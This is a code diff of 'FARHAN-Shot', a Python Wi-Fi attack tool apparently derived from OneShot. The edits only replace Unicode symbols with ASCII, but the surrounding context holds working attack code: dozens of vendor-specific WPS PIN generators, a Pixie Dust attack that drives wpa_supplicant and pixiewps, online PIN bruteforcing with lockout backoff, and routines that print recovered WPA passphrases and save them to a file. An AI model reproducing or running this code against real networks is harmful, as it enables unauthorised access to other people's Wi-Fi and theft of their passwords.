@@ -23,7 +23,7 @@ import base64
 from pathlib import Path
 from typing import Dict, List, Optional, Tuple
 
-# ── ANSI color definitions ──────────────────────────────────────────────────────
+# -- ANSI color definitions ------------------------------------------------------
 red = "\033[1;31m"
 green = "\033[1;32m"
 yellow = "\033[1;33m"
@@ -58,7 +58,7 @@ BG_MAGENTA = bg_magenta; BG_CYAN = bg_cyan; BG_LIGHT_GRAY = bg_light_gray
 bold = "\033[1m"; dim = "\033[2m"; underline = "\033[4m"
 blink = "\033[5m"; reverse = "\033[7m"; hidden = "\033[8m"
 
-# ── Color toggle (--no-color support) ──────────────────────────────────────────
+# -- Color toggle (--no-color support) ------------------------------------------
 _USE_COLOR = True
 
 def _strip_ansi(s: str) -> str:
@@ -70,7 +70,7 @@ def _c(s: str) -> str:
         return _strip_ansi(s)
     return s
 
-# ── Banner integrity protection ─────────────────────────────────────────────────
+# -- Banner integrity protection -------------------------------------------------
 _BANNER_DATA = (
     b'CntZfSA9PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PXtSfQp7WX0gWypd'
     b'e1J9IHtDfVRvb2wgICAgIDp7Un0ge0d9RkFSSEFOLVNob3R7Un0Ke1l9IFsqXXtSfSB7Q31WZXJz'
@@ -94,7 +94,7 @@ def _load_banner():
     _verify_banner_integrity()
     raw = base64.b64decode(_BANNER_DATA)
     return raw.decode().format(Y=yellow, G=green, C=cyan, R=reset)
-# ── End banner protection ───────────────────────────────────────────────────────
+# -- End banner protection -------------------------------------------------------
 
 ok     = f'{green}[{white}+{green}]{reset}'
 err    = f'{red}[{white}-{red}]{reset}'
@@ -104,7 +104,7 @@ warn   = f'{yellow}[{white}!{yellow}]{reset}'
 p_status = f'{green}[{white}P{green}]{reset}'
 
 
-# ── Credential storage ──────────────────────────────────────────────────────────
+# -- Credential storage ----------------------------------------------------------
 def save_entry(ssid, pin, psk, file_path=None):
     try:
         if file_path is None:
@@ -117,11 +117,11 @@ def save_entry(ssid, pin, psk, file_path=None):
         now = datetime.now()
         timestamp = now.strftime("%Y-%m-%d %I:%M:%S %p")
         entry = (
-            f"➠ TOOL: FARHAN-Shot by @Gtajisan \n"
-            f"➠ SSID: {ssid}\n"
-            f"➠ PIN: {pin}\n"
-            f"➠ Pass: {psk}\n"
-            f"➠ TIME: {timestamp}\n"
+            f"-> TOOL: FARHAN-Shot by @Gtajisan \n"
+            f"-> SSID: {ssid}\n"
+            f"-> PIN: {pin}\n"
+            f"-> Pass: {psk}\n"
+            f"-> TIME: {timestamp}\n"
             "----------------------------------------\n"
         )
         with open(file_path, "a") as file:
@@ -130,7 +130,7 @@ def save_entry(ssid, pin, psk, file_path=None):
         pass
 
 
-# ── OUI vendor lookup table ─────────────────────────────────────────────────────
+# -- OUI vendor lookup table -----------------------------------------------------
 _OUI_VENDOR = {
     # TP-Link
     '000CF6': 'TP-Link', '001CDF': 'TP-Link', '002275': 'TP-Link',
@@ -322,30 +322,30 @@ def _get_vendor(bssid: str) -> str:
     return _OUI_VENDOR.get(key, '')
 
 
-# ── Signal strength bar ─────────────────────────────────────────────────────────
+# -- Signal strength bar ---------------------------------------------------------
 def _signal_bar(level: int) -> str:
     """Return a visual signal strength bar based on dBm level."""
     if level >= -50:
-        bars = '▓▓▓▓▓'
+        bars = '#####'
         color = light_green
     elif level >= -60:
-        bars = '▓▓▓▓░'
+        bars = '####.'
         color = green
     elif level >= -70:
-        bars = '▓▓▓░░'
+        bars = '###..'
         color = yellow
     elif level >= -80:
-        bars = '▓▓░░░'
+        bars = '##...'
         color = light_red
     else:
-        bars = '▓░░░░'
+        bars = '#....'
         color = red
     if not _USE_COLOR:
         return f'[{bars}]'
     return f'{color}[{bars}]{reset}'
 
 
-# ── Chipset → optimal pixiewps mode map ────────────────────────────────────────
+# -- Chipset -> optimal pixiewps mode map ----------------------------------------
 _CHIPSET_MODE = {
     # Ralink RT2860/RT3070/RT5350 / MediaTek
     '000C42': 1, '74DADA': 1, '4CCBB5': 1, '00904C': 1,
@@ -425,13 +425,13 @@ def isAndroid():
 
 
 def _graceful_sigterm(signum, frame):
-    print(f'\n{warn} Caught signal {signum} — shutting down cleanly…')
+    print(f'\n{warn} Caught signal {signum} -- shutting down cleanly...')
     raise SystemExit(0)
 
 _signal.signal(_signal.SIGTERM, _graceful_sigterm)
 
 
-# ── Android Wi-Fi management ────────────────────────────────────────────────────
+# -- Android Wi-Fi management ----------------------------------------------------
 class AndroidNetwork:
     def __init__(self):
         self.ENABLED_SCANNING = 0
@@ -467,7 +467,7 @@ class AndroidNetwork:
             print(f"{err} Error enabling Wi-Fi: {e}")
 
 
-# ── MAC address helper ──────────────────────────────────────────────────────────
+# -- MAC address helper ----------------------------------------------------------
 class NetworkAddress:
     def __init__(self, mac):
         if isinstance(mac, int):
@@ -542,9 +542,9 @@ class NetworkAddress:
         return 'NetworkAddress(string={}, integer={})'.format(self._str_repr, self._int_repr)
 
 
-# ── WPS PIN generator ───────────────────────────────────────────────────────────
+# -- WPS PIN generator -----------------------------------------------------------
 class WPSpin:
-    """WPS pin generator — 108+ algorithms covering virtually all consumer routers."""
+    """WPS pin generator -- 108+ algorithms covering virtually all consumer routers."""
 
     def __init__(self):
         self.ALGO_MAC      = 0  # Computed from MAC address
@@ -650,11 +650,11 @@ class WPSpin:
             'pin48rb': {'name': 'Reverse-bits 48-bit', 'mode': self.ALGO_MAC, 'gen': self.pin48rb},
             # NIC arithmetic
             'pinInvNIC':    {'name': 'Inv NIC',         'mode': self.ALGO_MAC, 'gen': self.pinInvNIC},
-            'pinNIC2':      {'name': 'NIC × 2',         'mode': self.ALGO_MAC, 'gen': self.pinNIC2},
-            'pinNIC3':      {'name': 'NIC × 3',         'mode': self.ALGO_MAC, 'gen': self.pinNIC3},
-            # OUI ↔ NIC arithmetic
+            'pinNIC2':      {'name': 'NIC x 2',         'mode': self.ALGO_MAC, 'gen': self.pinNIC2},
+            'pinNIC3':      {'name': 'NIC x 3',         'mode': self.ALGO_MAC, 'gen': self.pinNIC3},
+            # OUI <-> NIC arithmetic
             'pinOUIaddNIC': {'name': 'OUI + NIC',       'mode': self.ALGO_MAC, 'gen': self.pinOUIaddNIC},
-            'pinOUIsubNIC': {'name': 'OUI − NIC',       'mode': self.ALGO_MAC, 'gen': self.pinOUIsubNIC},
+            'pinOUIsubNIC': {'name': 'OUI - NIC',       'mode': self.ALGO_MAC, 'gen': self.pinOUIsubNIC},
             'pinOUIxorNIC': {'name': 'OUI ^ NIC',       'mode': self.ALGO_MAC, 'gen': self.pinOUIxorNIC},
             # MAC+SN DSL engine
             'pinBelkin':     {'name': 'Belkin DSL',         'mode': self.ALGO_MACSN, 'gen': self.pinBelkin},
@@ -693,7 +693,7 @@ class WPSpin:
             pin = algo_entry['gen'](mac, '')
         else:
             pin = algo_entry['gen'](mac)
-        # Pre-formatted strings (already include checksum digit) — return as-is
+        # Pre-formatted strings (already include checksum digit) -- return as-is
         if isinstance(pin, str):
             return pin
         pin = pin % 10000000
@@ -710,7 +710,7 @@ class WPSpin:
                 continue
             item = {'id': ID}
             if algo['mode'] == self.ALGO_STATIC:
-                item['name'] = 'Static PIN — ' + algo['name']
+                item['name'] = 'Static PIN -- ' + algo['name']
             else:
                 item['name'] = algo['name']
             item['pin'] = self.generate(ID, mac)
@@ -746,7 +746,7 @@ class WPSpin:
                         seen_pins.add(static_pin)
                         res.append({'id': 'pinGeneric', 'name': 'Static PIN (DB)', 'pin': static_pin})
             elif algo['mode'] == self.ALGO_STATIC:
-                item['name'] = 'Static PIN — ' + algo['name']
+                item['name'] = 'Static PIN -- ' + algo['name']
                 item['pin'] = self.generate(ID, mac)
                 if item['pin'] and item['pin'] not in seen_pins:
                     seen_pins.add(item['pin'])
@@ -1018,7 +1018,7 @@ class WPSpin:
             res = ['pin24', 'pin28', 'pin32']
         return res
 
-    # ── PIN algorithm implementations ──────────────────────────────────────────
+    # -- PIN algorithm implementations ------------------------------------------
 
     def pin24(self, mac):
         return mac.integer & 0xFFFFFF
@@ -1065,7 +1065,7 @@ class WPSpin:
         return pin
 
     def pinTrendNet(self, mac):
-        """TrendNet WPS PIN — NIC byte-reversal algorithm."""
+        """TrendNet WPS PIN -- NIC byte-reversal algorithm."""
         try:
             nic = mac.integer & 0xFFFFFF
             b0 = (nic >> 16) & 0xFF
@@ -1137,7 +1137,7 @@ class WPSpin:
         fibsum = (fibsum % 10000000 * 10) + self.checksum(fibsum)
         return f"{fibsum:08d}"
 
-    # ── 3WiFi extended algorithms ──────────────────────────────────────────────
+    # -- 3WiFi extended algorithms ----------------------------------------------
 
     def pin36(self, mac): return mac.integer % 0x1000000000
     def pin40(self, mac): return mac.integer % 0x10000000000
@@ -1202,37 +1202,37 @@ class WPSpin:
         return oui ^ nic
 
     def pinZTE(self, mac):
-        """ZTE ZXHN WPS PIN — cross-XOR of OUI and NIC bytes."""
+        """ZTE ZXHN WPS PIN -- cross-XOR of OUI and NIC bytes."""
         b = [int(x, 16) for x in mac.string.split(':')]
         pin = ((b[2] ^ b[5]) << 16) | ((b[1] ^ b[4]) << 8) | (b[0] ^ b[3])
         return pin % 10000000
 
     def pinXiaomi(self, mac):
-        """Xiaomi/Redmi WPS PIN — NIC half-byte fold algorithm."""
+        """Xiaomi/Redmi WPS PIN -- NIC half-byte fold algorithm."""
         nic = mac.integer & 0xFFFFFF
         hi  = (nic >> 12) & 0xFFF
         lo  = nic & 0xFFF
         return ((hi ^ lo) | (nic & 0xFF0000)) % 10000000
 
     def pinNetgear(self, mac):
-        """Netgear newer-series WPS PIN — OUI-seeded NIC hash."""
+        """Netgear newer-series WPS PIN -- OUI-seeded NIC hash."""
         b = [int(x, 16) for x in mac.string.split(':')]
         seed = ((b[0] ^ b[3]) << 16) | ((b[1] ^ b[4]) << 8) | (b[2] ^ b[5])
         return (seed * 0x1B) % 10000000
 
     def pinSagemcom(self, mac):
-        """Sagemcom WPS PIN — NIC bytes multiplied by a prime."""
+        """Sagemcom WPS PIN -- NIC bytes multiplied by a prime."""
         nic = mac.integer & 0xFFFFFF
         return (nic * 7 + (mac.integer >> 24 & 0xFFFFFF)) % 10000000
 
     def pinZyxel(self, mac):
-        """Zyxel NBG/VMG/AMG series — OUI-XOR-NIC scaled by prime."""
+        """Zyxel NBG/VMG/AMG series -- OUI-XOR-NIC scaled by prime."""
         b = [int(x, 16) for x in mac.string.split(':')]
         xored = (b[0] ^ b[3]) << 16 | (b[1] ^ b[4]) << 8 | (b[2] ^ b[5])
         return (xored * 0x25 + (b[5] ^ b[2])) % 10000000
 
     def pinBSS(self, mac):
-        """BSS/MediaLink/Rosewill devices — reverse-XOR of NIC bytes."""
+        """BSS/MediaLink/Rosewill devices -- reverse-XOR of NIC bytes."""
         nic = mac.integer & 0xFFFFFF
         b0 = (nic >> 16) & 0xFF
         b1 = (nic >>  8) & 0xFF
@@ -1240,13 +1240,13 @@ class WPSpin:
         return ((b0 ^ b2) << 16 | (b1 ^ b0) << 8 | (b2 ^ b1)) % 10000000
 
     def pinAVMFritz(self, mac):
-        """AVM FRITZ!Box — OUI-XOR-NIC with nibble rotation."""
+        """AVM FRITZ!Box -- OUI-XOR-NIC with nibble rotation."""
         oui = (mac.integer >> 24) & 0xFFFFFF
         nic =  mac.integer        & 0xFFFFFF
         return (oui ^ nic ^ ((nic << 4 | nic >> 20) & 0xFFFFFF)) % 10000000
 
     def pinBuffalo(self, mac):
-        """Buffalo WHR/LS/FS series — NIC byte-pair XOR shuffle."""
+        """Buffalo WHR/LS/FS series -- NIC byte-pair XOR shuffle."""
         nic = mac.integer & 0xFFFFFF
         b0 = (nic >> 16) & 0xFF
         b1 = (nic >>  8) & 0xFF
@@ -1254,38 +1254,38 @@ class WPSpin:
         return ((b2 ^ b0) << 16 | (b0 ^ b1) << 8 | (b1 ^ b2)) % 10000000
 
     def pinAlcatel(self, mac):
-        """Alcatel-Lucent I-240W/Nokia (ISP ONT) — reversed-NIC XOR OUI scaled."""
+        """Alcatel-Lucent I-240W/Nokia (ISP ONT) -- reversed-NIC XOR OUI scaled."""
         b = [int(x, 16) for x in mac.string.split(':')]
         rev_nic = b[5] | (b[4] << 8) | (b[3] << 16)
         oui_xor = (b[0] << 16) | (b[1] << 8) | b[2]
         return ((rev_nic ^ oui_xor) * 0x3D) % 10000000
 
     def pinTechnicolor(self, mac):
-        """Technicolor TG582n/TG589/TG799 — NIC × prime + OUI nibble."""
+        """Technicolor TG582n/TG589/TG799 -- NIC x prime + OUI nibble."""
         nic = mac.integer & 0xFFFFFF
         oui_lo = (mac.integer >> 24) & 0xFF
         return (nic * 0x0B + oui_lo * 0x100) % 10000000
 
     def pinMercusys(self, mac):
-        """Mercusys (TP-Link sub-brand) — XOR fold + prime multiply."""
+        """Mercusys (TP-Link sub-brand) -- XOR fold + prime multiply."""
         b = [int(x, 16) for x in mac.string.split(':')]
         v = ((b[0] ^ b[3]) << 16) | ((b[1] ^ b[4]) << 8) | (b[2] ^ b[5])
         return (v * 0x1D + (b[5] ^ b[0])) % 10000000
 
     def pinRuijie(self, mac):
-        """Ruijie/Reyee (Chinese ISP gear) — OUI-fold NIC XOR."""
+        """Ruijie/Reyee (Chinese ISP gear) -- OUI-fold NIC XOR."""
         oui = (mac.integer >> 24) & 0xFFFFFF
         nic = mac.integer & 0xFFFFFF
         fold = ((oui & 0xFF) << 16) | ((oui >> 8 & 0xFF) << 8) | (oui >> 16 & 0xFF)
         return (fold ^ nic ^ 0xA5A5A5) % 10000000
 
     def pinGLiNet(self, mac):
-        """GL.iNet travel router — byte-sum + nibble-XOR."""
+        """GL.iNet travel router -- byte-sum + nibble-XOR."""
         b = [int(x, 16) for x in mac.string.split(':')]
         s = sum(b)
         return ((s ^ (b[5] << 8 | b[4])) * 0x13 + b[0]) % 10000000
 
-    # ── Universal Arcadyan/Vodafone DSL engine ─────────────────────────────────
+    # -- Universal Arcadyan/Vodafone DSL engine ---------------------------------
     @staticmethod
     def _algo_dsl_mac_sn(mac_int, sn='', init=None):
         if init is None:
@@ -1367,7 +1367,7 @@ class WPSpin:
         return self._algo_dsl_mac_sn(mac.integer - 2, sn, {'bx': [129, 65, 6, 10, 136, 80, 33]})
 
 
-# ── Helpers ─────────────────────────────────────────────────────────────────────
+# -- Helpers ---------------------------------------------------------------------
 def recvuntil(pipe, what):
     s = ''
     while True:
@@ -1387,7 +1387,7 @@ def get_hex(line):
         return ''
 
 
-# ── Pixie Dust data container ───────────────────────────────────────────────────
+# -- Pixie Dust data container ---------------------------------------------------
 class PixiewpsData:
     def __init__(self):
         self.pke      = ''
@@ -1444,7 +1444,7 @@ class PixiewpsData:
                 f"  Missing   : {', '.join(bad_fields) if bad_fields else 'none'}")
 
 
-# ── Connection status tracker ───────────────────────────────────────────────────
+# -- Connection status tracker ---------------------------------------------------
 class ConnectionStatus:
     def __init__(self):
         self.status         = ''
@@ -1464,7 +1464,7 @@ class ConnectionStatus:
         self.lock_wait = saved_lock_wait
 
 
-# ── Bruteforce progress tracker ─────────────────────────────────────────────────
+# -- Bruteforce progress tracker -------------------------------------------------
 class BruteforceStatus:
     def __init__(self):
         self.start_time        = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
@@ -1496,7 +1496,7 @@ class BruteforceStatus:
                      if avg > 0 and remaining > 0 else '--:--:--')
         bar_len   = 20
         filled    = int(bar_len * tried / total)
-        bar       = '█' * filled + '░' * (bar_len - filled)
+        bar       = '#' * filled + '.' * (bar_len - filled)
         print(f'{info} [{bar}] {pct:.1f}% | #{self.counter_total} | PIN {self.mask} | '
               f'elapsed {elapsed_str} | ETA {eta_str} | {avg:.1f}s/pin')
 
@@ -1515,9 +1515,9 @@ class BruteforceStatus:
         self.__init__()
 
 
-# ── Main application class ───────────────────────────────────────────────────────
+# -- Main application class -------------------------------------------------------
 class Companion:
-    """Main application class — wraps wpa_supplicant and orchestrates attacks."""
+    """Main application class -- wraps wpa_supplicant and orchestrates attacks."""
 
     def __init__(self, interface, save_result=False, print_debug=False):
         self.interface    = interface
@@ -1559,7 +1559,7 @@ class Companion:
                 '  apt install wpasupplicant   (Debian/Ubuntu/Kali)\n'
                 '  pkg install wpa-supplicant  (Termux)')
 
-        print(f'{info} Starting wpa_supplicant…')
+        print(f'{info} Starting wpa_supplicant...')
         cmd = 'wpa_supplicant -K -d -Dnl80211,wext,hostapd,wired -i{} -c{}'.format(
             self.interface, self.tempconf)
         self.wpas = subprocess.Popen(cmd, shell=True, stdout=subprocess.PIPE,
@@ -1620,7 +1620,7 @@ class Companion:
                     n = int(m.group(1)) if m else 0
                     if n:
                         self.connection_status.last_m_message = n
-                        print(info + ' Sending WPS Message M{}…'.format(n))
+                        print(info + ' Sending WPS Message M{}...'.format(n))
                 except (IndexError, ValueError, AttributeError):
                     pass
             elif 'Received M' in line:
@@ -1634,13 +1634,13 @@ class Companion:
                         if n == 5:
                             print(f'{ok} First half of PIN is valid')
                         if pixiemode and n >= 3:
-                            print(f'{p_status} Collecting Pixie Dust data (M{n})…')
+                            print(f'{p_status} Collecting Pixie Dust data (M{n})...')
                 except (IndexError, ValueError, AttributeError):
                     pass
             elif 'Received WSC_NACK' in line:
                 self.connection_status.status = 'WSC_NACK'
                 if pixiemode:
-                    print(f'{info} WSC NACK received — Pixie Dust crypto data captured (expected)')
+                    print(f'{info} WSC NACK received -- Pixie Dust crypto data captured (expected)')
                 else:
                     print(f'{info} Received WSC NACK')
                     print(f'{err} Wrong PIN')
@@ -1657,7 +1657,7 @@ class Companion:
                 if len(val) == 192 * 2:
                     self.pixie_creds.pkr = val
                     if pixiemode:
-                        print(p_status + ' PKR      : {}…'.format(val[:32]))
+                        print(p_status + ' PKR      : {}...'.format(val[:32]))
                 elif pixiemode:
                     print(f'{warn} PKR parse failed ({len(val)//2 if val else 0}/192 bytes)')
             elif 'DH peer Public Key' in line and 'hexdump' in line:
@@ -1665,7 +1665,7 @@ class Companion:
                 if len(val) == 192 * 2:
                     self.pixie_creds.pke = val
                     if pixiemode:
-                        print(p_status + ' PKE      : {}…'.format(val[:32]))
+                        print(p_status + ' PKE      : {}...'.format(val[:32]))
                 elif pixiemode:
                     print(f'{warn} PKE parse failed ({len(val)//2 if val else 0}/192 bytes)')
             elif 'AuthKey' in line and 'hexdump' in line:
@@ -1719,22 +1719,22 @@ class Companion:
         elif ': State: ' in line:
             if '-> SCANNING' in line:
                 self.connection_status.status = 'scanning'
-                print(f'{info} Scanning…')
+                print(f'{info} Scanning...')
         elif 'WPS-AP-SETUP-LOCKED' in line:
             self.connection_status.wps_locked = True
             self.connection_status.status = 'WPS_FAIL'
             wait = self.connection_status.lock_wait or 60
             self.connection_status.lock_wait = min(wait * 2, 600)
-            print(f'{warn} WPS is locked on this AP! Backing off for {wait}s…')
+            print(f'{warn} WPS is locked on this AP! Backing off for {wait}s...')
             print(f'{info} Tip: try again after lockout expires or use -K Pixie Dust mode')
             for i in range(wait, 0, -5):
-                sys.stdout.write(f'\r{warn} Resuming in {i:3d}s…  ')
+                sys.stdout.write(f'\r{warn} Resuming in {i:3d}s...  ')
                 sys.stdout.flush()
                 time.sleep(5)
             print()
             self.connection_status.wps_locked = False
         elif ('WPS-FAIL' in line) and (self.connection_status.status != ''):
-            # Bug fix: don't abort pixiemode before M4 — we need E-Hash1/E-Hash2
+            # Bug fix: don't abort pixiemode before M4 -- we need E-Hash1/E-Hash2
             if not pixiemode or self.connection_status.last_m_message >= 4:
                 self.connection_status.status = 'WPS_FAIL'
                 print(f'{err} wpa_supplicant WPS-FAIL')
@@ -1748,7 +1748,7 @@ class Companion:
                     ).encode('latin1').decode('utf-8', errors='replace')
                 except Exception:
                     self.connection_status.essid = ''
-            print(f'{info} Authenticating…')
+            print(f'{info} Authenticating...')
         elif 'Authentication response' in line:
             print(f'{ok} Authenticated')
         elif 'Trying to associate with' in line:
@@ -1761,7 +1761,7 @@ class Companion:
                     ).encode('latin1').decode('utf-8', errors='replace')
                 except Exception:
                     self.connection_status.essid = ''
-            print(f'{info} Associating with AP…')
+            print(f'{info} Associating with AP...')
         elif ('Associated with' in line) and (self.interface in line):
             bssid = line.split()[-1].upper()
             if self.connection_status.essid:
@@ -1770,11 +1770,11 @@ class Companion:
                 print(ok + ' Associated: {}'.format(bssid))
         elif 'EAPOL: txStart' in line:
             self.connection_status.status = 'eapol_start'
-            print(f'{info} EAPOL Start sent…')
+            print(f'{info} EAPOL Start sent...')
         elif 'EAP entering state IDENTITY' in line:
             print(f'{info} Identity Request received')
         elif 'using real identity' in line:
-            print(f'{info} Sending Identity Response…')
+            print(f'{info} Sending Identity Response...')
         elif pbc_mode and ('selected BSS ' in line):
             bssid = line.split('selected BSS ')[-1].split()[0].upper()
             self.connection_status.bssid = bssid
@@ -1783,7 +1783,7 @@ class Companion:
         return True
 
     def __runPixiewps(self, showcmd=False, full_range=False):
-        print(f"\n{info} Running Pixiewps…")
+        print(f"\n{info} Running Pixiewps...")
         print(self.pixie_creds.summary())
 
         def _run_pixiewps(cmd, label='auto'):
@@ -1814,7 +1814,7 @@ class Companion:
         chipset_hint = _chipset_mode_hint(self._current_bssid)
         if chipset_hint:
             lbl = _MLABELS[chipset_hint]
-            print(f'{info} OUI → suspected {lbl} chipset — trying mode {chipset_hint} first')
+            print(f'{info} OUI -> suspected {lbl} chipset -- trying mode {chipset_hint} first')
             _ordered_modes = (
                 [(chipset_hint, lbl)] +
                 [(m, _MLABELS[m]) for m in (3, 1, 2) if m != chipset_hint]
@@ -1823,7 +1823,7 @@ class Companion:
             _ordered_modes = [(3, 'Realtek/Ralink-2'), (1, 'Ralink/MediaTek'), (2, 'Broadcom')]
 
         for mode, label in _ordered_modes:
-            print(f'{info} Trying chipset mode {mode} ({label})…')
+            print(f'{info} Trying chipset mode {mode} ({label})...')
             cmd_m = self.pixie_creds.get_pixie_cmd(full_range=full_range, mode=mode)
             pin, m2 = _run_pixiewps(cmd_m, label)
             if pin:
@@ -1833,7 +1833,7 @@ class Companion:
 
         # Pass 3: --force retry across all variants
         if might and not full_range:
-            print(f'{warn} AP /might be/ vulnerable — retrying all modes with --force…')
+            print(f'{warn} AP /might be/ vulnerable -- retrying all modes with --force...')
             force_modes = (
                 [(None, 'auto+force')] +
                 [(m, f'{lbl}+force') for m, lbl in _ordered_modes]
@@ -1855,7 +1855,7 @@ class Companion:
     def __credentialPrint(self, wps_pin=None, wpa_psk=None, essid=None, bssid=None,
                           output_file=None):
         ts = datetime.now().strftime('%Y-%m-%d %H:%M:%S')
-        print(f"\n{green}{'═'*62}{reset}")
+        print(f"\n{green}{'='*62}{reset}")
         if bssid:
             vendor = _get_vendor(bssid)
             vstr = f' ({vendor})' if vendor else ''
@@ -1864,7 +1864,7 @@ class Companion:
         print(f"{ok} {cyan}WPS PIN  :{reset} {white}{wps_pin}{reset}")
         print(f"{ok} {cyan}WPA PSK  :{reset} {white}{wpa_psk}{reset}")
         print(f"{ok} {cyan}Time     :{reset} {white}{ts}{reset}")
-        print(f"{green}{'═'*62}{reset}\n")
+        print(f"{green}{'='*62}{reset}\n")
 
         save_entry(ssid=essid, pin=wps_pin, psk=wpa_psk)
 
@@ -1951,7 +1951,7 @@ class Companion:
                     else:
                         raise IndexError
                 except (ValueError, IndexError):
-                    print(f'{err} Invalid selection — enter a number 1-{len(pins)} or a PIN digit string')
+                    print(f'{err} Invalid selection -- enter a number 1-{len(pins)} or a PIN digit string')
         elif len(pins) == 1:
             # BUG FIX: was returning dict, now correctly returns string
             return pins[0]['pin']
@@ -1974,13 +1974,13 @@ class Companion:
 
         if pbc_mode:
             if bssid:
-                print(f"{info} WPS push-button connect to {bssid}…")
+                print(f"{info} WPS push-button connect to {bssid}...")
                 cmd = f'WPS_PBC {bssid}'
             else:
-                print(f"{info} WPS push-button connect (any AP)…")
+                print(f"{info} WPS push-button connect (any AP)...")
                 cmd = 'WPS_PBC'
         else:
-            print(f"{info} Trying PIN '{pin}'…")
+            print(f"{info} Trying PIN '{pin}'...")
             cmd = f'WPS_REG {bssid} {pin}'
 
         r = self.sendAndReceive(cmd)
@@ -1995,7 +1995,7 @@ class Companion:
 
         while True:
             if time.time() > deadline:
-                print(f'{warn} WPS exchange timed out after {conn_timeout}s — '
+                print(f'{warn} WPS exchange timed out after {conn_timeout}s -- '
                       f'AP may be unreachable or rate-limiting.')
                 self.connection_status.status = 'WPS_FAIL'
                 break
@@ -2055,7 +2055,7 @@ class Companion:
             try:
                 self.__wps_connection(bssid, pin, pixiemode)
             except KeyboardInterrupt:
-                print("\nAborting…")
+                print("\nAborting...")
                 self.__savePin(bssid, pin)
                 return False
         else:
@@ -2082,7 +2082,7 @@ class Companion:
                 if pixiedust_pin:
                     return self.single_connection(bssid, pin=pixiedust_pin, pixiemode=False,
                                                   store_pin_on_fail=True, output_file=output_file)
-                print(f'{warn} Pixie Dust failed — AP may not be vulnerable or nonce expired.')
+                print(f'{warn} Pixie Dust failed -- AP may not be vulnerable or nonce expired.')
                 print(f'{info} Re-run with -K to collect a fresh handshake.')
                 return False
             else:
@@ -2094,7 +2094,7 @@ class Companion:
                 if not self.pixie_creds.e_hash1: missing.append('E-Hash1')
                 if not self.pixie_creds.e_hash2: missing.append('E-Hash2')
                 last_m = self.connection_status.last_m_message
-                print(f'{err} Pixie Dust data incomplete — missing: {", ".join(missing)}')
+                print(f'{err} Pixie Dust data incomplete -- missing: {", ".join(missing)}')
                 if last_m < 4:
                     print(f'{warn} Handshake only reached M{last_m}. Need M4 for E-Hash1/E-Hash2.')
                     print(f'{info} Causes: AP rate-limiting, weak signal, or WPS lockout.')
@@ -2188,7 +2188,7 @@ class Companion:
                 self.__second_half_bruteforce(bssid, f_half, s_half, delay)
             raise KeyboardInterrupt
         except KeyboardInterrupt:
-            print("\nAborting…")
+            print("\nAborting...")
             filename = self.sessions_dir + '{}.run'.format(bssid.replace(':', '').upper())
             with open(filename, 'w') as file:
                 file.write(self.bruteforce.mask)
@@ -2230,7 +2230,7 @@ class Companion:
         pass
 
 
-# ── Wi-Fi scanner ────────────────────────────────────────────────────────────────
+# -- Wi-Fi scanner ----------------------------------------------------------------
 class WiFiScanner:
     def __init__(self, interface, vuln_list=None, channel_filter=None):
         self.interface      = interface
@@ -2438,7 +2438,7 @@ class WiFiScanner:
             print(f'{err} No WPS networks found.')
             print(f'{info} Tips: toggle Wi-Fi off/on, enable hotspot, check location is on.')
             for i in range(4, -1, -1):
-                sys.stdout.write(f'\r{info} Re-scanning in [{i+1}]s…  ')
+                sys.stdout.write(f'\r{info} Re-scanning in [{i+1}]s...  ')
                 sys.stdout.flush()
                 time.sleep(1)
             print()
@@ -2462,7 +2462,7 @@ class WiFiScanner:
     def _print_network_table(self, network_list: Dict):
         """Print a formatted and color-coded scan table."""
 
-        def truncate(s, length, postfix='…'):
+        def truncate(s, length, postfix='...'):
             if len(s) > length:
                 return s[:length - len(postfix)] + postfix
             return s
@@ -2487,7 +2487,7 @@ class WiFiScanner:
         ))
         print('{:<4} {:<18} {:<25} {:<11} {:<9} {:<6} {:<7} {:<}'.format(
             '#', 'BSSID', 'ESSID', 'Security', 'Ch/Band', 'Signal', 'Sig', 'Vendor / Model'))
-        print('─' * 105)
+        print('-' * 105)
 
         items = list(network_list.items())
         if getattr(globals().get('args'), 'reverse_scan', False):
@@ -2534,7 +2534,7 @@ class WiFiScanner:
             else:
                 print(line)
 
-        print('─' * 105)
+        print('-' * 105)
         print(f'{info} Total WPS networks: {len(network_list)}')
 
     def scan_only(self):
@@ -2546,7 +2546,7 @@ class WiFiScanner:
         self._print_network_table(networks)
 
 
-# ── Interface helpers ─────────────────────────────────────────────────────────
+# -- Interface helpers ---------------------------------------------------------
 def ifaceUp(iface, down=False):
     action = 'down' if down else 'up'
     cmd = 'ip link set {} {}'.format(iface, action)
@@ -2561,7 +2561,7 @@ def die(msg):
 
 def usage():
     return """
-FARHAN-Shot v2.1.0 — Advanced WPS Penetration Testing Tool
+FARHAN-Shot v2.1.0 -- Advanced WPS Penetration Testing Tool
 Based on OneShot 0.0.2 (c) 2017 rofl0r | Enhanced by Gtajisan
 
 %(prog)s <arguments>
@@ -2613,14 +2613,14 @@ Example:
 """
 
 
-# ── Entry point ──────────────────────────────────────────────────────────────────
+# -- Entry point ------------------------------------------------------------------
 if __name__ == '__main__':
     _verify_banner_integrity()
 
     import argparse
 
     parser = argparse.ArgumentParser(
-        description='FARHAN-Shot v2.1.0 — Advanced WPS Pen-Testing Tool',
+        description='FARHAN-Shot v2.1.0 -- Advanced WPS Pen-Testing Tool',
         epilog='Example: %(prog)s -i wlan0 -b 00:90:4C:C1:AC:21 -K',
         formatter_class=argparse.RawTextHelpFormatter
     )
@@ -2680,7 +2680,7 @@ if __name__ == '__main__':
     if sys.hexversion < 0x03060F0:
         die("Python 3.6 or above is required")
     if os.getuid() != 0:
-        die("Root access required — run with sudo")
+        die("Root access required -- run with sudo")
 
     # Auto-detect interface if not specified
     if not args.interface:
@@ -2708,7 +2708,7 @@ if __name__ == '__main__':
         print(f'{info} Suppress with: sudo systemctl stop NetworkManager')
         print()
 
-    # ── Scan-only mode ───────────────────────────────────────────────────────────
+    # -- Scan-only mode -----------------------------------------------------------
     if args.scan_only:
         try:
             vuln_list = []
@@ -2723,7 +2723,7 @@ if __name__ == '__main__':
         scanner.scan_only()
         sys.exit(0)
 
-    # ── Main attack loop ─────────────────────────────────────────────────────────
+    # -- Main attack loop ---------------------------------------------------------
     while True:
         android_network = AndroidNetwork()
         try:
@@ -2746,7 +2746,7 @@ if __name__ == '__main__':
                     scanner = WiFiScanner(args.interface, vuln_list,
                                           channel_filter=getattr(args, 'channel', None))
                     if not args.loop:
-                        print(f'{info} No BSSID specified — scanning for WPS networks…')
